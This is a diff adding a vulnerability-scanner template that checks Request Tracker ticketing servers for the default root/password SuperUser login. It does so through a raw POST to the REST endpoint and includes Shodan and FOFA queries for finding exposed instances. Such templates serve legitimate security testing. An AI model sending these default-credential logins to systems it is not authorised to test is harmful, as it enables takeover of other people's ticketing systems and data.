@@ -1,0 +1,51 @@
+id: request-tracker-default-login
+
+info:
+  name: Request Tracker - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Request Tracker creates the SuperUser account root with the password password from etc/initialdata when the database is initialized, and the password stays valid until it is changed. An attacker who logs in with these credentials gets full control over every queue, ticket, user and configuration of the ticketing system.
+  reference:
+    - https://github.com/bestpractical/rt/blob/rt-5.0.11/etc/initialdata
+    - https://docs.bestpractical.com/rt/latest/README.html
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:bestpractical:request_tracker:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: bestpractical
+    product: request_tracker
+    shodan-query: http.favicon.hash:203612613
+    fofa-query: icon_hash="203612613"
+  tags: request-tracker,rt,default-login
+
+variables:
+  username: "root"
+  password: "password"
+
+http:
+  - raw:
+      - |
+        POST /REST/1.0/ HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        user={{username}}&pass={{password}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("RT/[0-9.]+ 200 Ok", body)'
+          - 'contains(content_type, "text/plain")'
+          - 'status_code == 200'
+        condition: and
+
+    extractors:
+      - type: regex
+        group: 1
+        regex:
+          - 'RT/([0-9.]+) 200 Ok'
